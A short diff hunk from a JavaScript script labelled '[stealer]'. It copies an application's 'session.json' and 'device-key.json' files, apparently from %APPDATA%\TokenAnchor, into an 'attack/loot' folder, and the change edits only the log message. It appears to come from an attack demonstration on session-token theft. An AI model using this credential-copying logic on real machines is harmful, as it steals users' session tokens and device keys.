@@ -15,5 +15,5 @@ fs.mkdirSync(loot);
 for (const file of ['session.json', 'device-key.json']) {
   if (!fs.existsSync(path.join(src, file))) continue;
   fs.copyFileSync(path.join(src, file), path.join(loot, file));
-  console.log(`[stealer] copied ${path.join(src, file)} -> attack/loot/${file}`);
+  console.log(`[stealer] copied %APPDATA%\\TokenAnchor\\${file} -> attack/loot/${file}`);
 }
